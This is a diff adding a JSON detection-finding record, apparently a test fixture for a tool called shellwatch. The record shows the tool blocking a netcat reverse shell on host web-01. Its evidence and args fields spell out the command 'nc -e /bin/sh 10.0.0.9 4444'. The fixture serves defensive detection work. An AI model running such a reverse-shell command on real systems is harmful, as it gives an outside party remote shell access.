@@ -1,0 +1,191 @@
+{
+  "activity_id": 1,
+  "activity_name": "Create",
+  "category_uid": 2,
+  "category_name": "Findings",
+  "class_uid": 2004,
+  "class_name": "Detection Finding",
+  "type_uid": 200401,
+  "type_name": "Detection Finding: Create",
+  "time": 1767323045000,
+  "time_dt": "2026-01-02T03:04:05.000006789Z",
+  "severity_id": 5,
+  "severity": "Critical",
+  "status_id": 1,
+  "status": "New",
+  "is_alert": true,
+  "action_id": 2,
+  "action": "Denied",
+  "disposition_id": 2,
+  "disposition": "Blocked",
+  "message": "direct-shell: nc (pid 42): first reason; second reason; the execution was refused",
+  "metadata": {
+    "version": "1.10.0",
+    "product": {
+      "name": "shellwatch",
+      "vendor_name": "shellwatch",
+      "version": "1.2.3"
+    },
+    "profiles": [
+      "host",
+      "datetime",
+      "security_control"
+    ],
+    "uid": "RUN42-1",
+    "sequence": 1
+  },
+  "finding_info": {
+    "uid": "RUN42-incident-1",
+    "title": "direct-shell: nc (pid 42)",
+    "desc": "first reason; second reason; the execution was refused",
+    "created_time": 1767323045000,
+    "analytic": {
+      "type_id": 1,
+      "type": "Rule",
+      "uid": "R1",
+      "name": "direct-shell",
+      "desc": "Standard input, output or error of a process is a network socket."
+    },
+    "attacks": [
+      {
+        "tactic": {
+          "uid": "TA0002",
+          "name": "Execution"
+        },
+        "technique": {
+          "uid": "T1059",
+          "name": "Command and Scripting Interpreter"
+        },
+        "sub_technique": {
+          "uid": "T1059.004",
+          "name": "Unix Shell"
+        }
+      }
+    ]
+  },
+  "device": {
+    "hostname": "web-01",
+    "boot_uid": "0b5c1f9e-1111-2222-3333-444455556666",
+    "type_id": 0,
+    "type": "Unknown"
+  },
+  "actor": {
+    "process": {
+      "pid": 42,
+      "uid": "0b5c1f9e-1111-2222-3333-444455556666-42-3540000000000",
+      "name": "nc"
+    },
+    "user": {
+      "uid": "1000"
+    }
+  },
+  "evidences": [
+    {
+      "name": "subject",
+      "process": {
+        "pid": 42,
+        "uid": "0b5c1f9e-1111-2222-3333-444455556666-42-3540000000000",
+        "name": "nc",
+        "cmd_line": "nc -e /bin/sh 10.0.0.9 4444",
+        "created_time": 1767322985000,
+        "created_time_dt": "2026-01-02T03:03:05.000006789Z",
+        "file": {
+          "name": "nc.openbsd",
+          "path": "/usr/bin/nc.openbsd",
+          "type_id": 1
+        },
+        "user": {
+          "uid": "1001"
+        },
+        "parent_process": {
+          "pid": 7,
+          "uid": "0b5c1f9e-1111-2222-3333-444455556666-7-3540000000000",
+          "name": "sshd",
+          "path": "/usr/sbin/sshd"
+        },
+        "ancestry": [
+          {
+            "pid": 7,
+            "uid": "0b5c1f9e-1111-2222-3333-444455556666-7-3540000000000",
+            "name": "sshd",
+            "path": "/usr/sbin/sshd"
+          },
+          {
+            "pid": 1,
+            "uid": "0b5c1f9e-1111-2222-3333-444455556666-1-0",
+            "name": "systemd",
+            "path": "/usr/lib/systemd/systemd"
+          }
+        ]
+      },
+      "file": {
+        "name": "sh",
+        "path": "/bin/sh",
+        "type_id": 1,
+        "uid": "700",
+        "owner": {
+          "uid": "0"
+        }
+      },
+      "src_endpoint": {
+        "ip": "10.0.0.5",
+        "port": 40000
+      },
+      "dst_endpoint": {
+        "ip": "10.0.0.9",
+        "port": 4444
+      },
+      "connection_info": {
+        "direction_id": 0,
+        "protocol_ver_id": 4,
+        "protocol_num": 6,
+        "protocol_name": "tcp"
+      },
+      "container": {
+        "uid": "3f2a9c1d3f2a"
+      }
+    }
+  ],
+  "unmapped": {
+    "incident": {
+      "id": 1,
+      "change": "opened",
+      "rules": [
+        "R1"
+      ],
+      "signals": 1,
+      "refusals": 1,
+      "root_entity_id": "0b5c1f9e-1111-2222-3333-444455556666-42-3540000000000"
+    },
+    "reasons": [
+      "first reason",
+      "second reason",
+      "the execution was refused"
+    ],
+    "trigger": "refused",
+    "file": "/usr/bin/nc.openbsd",
+    "image": "nc.openbsd",
+    "stdio": [
+      "socket",
+      "socket",
+      "closed"
+    ],
+    "cgroup": "/system.slice/ssh.service",
+    "lineage_complete": true,
+    "refused": {
+      "file": "/bin/sh",
+      "image": "dash",
+      "by_file": true,
+      "by_asker": false
+    },
+    "args": [
+      "nc",
+      "-e",
+      "/bin/sh",
+      "10.0.0.9",
+      "4444"
+    ],
+    "file_gid": "0",
+    "file_mode": "0755"
+  }
+}
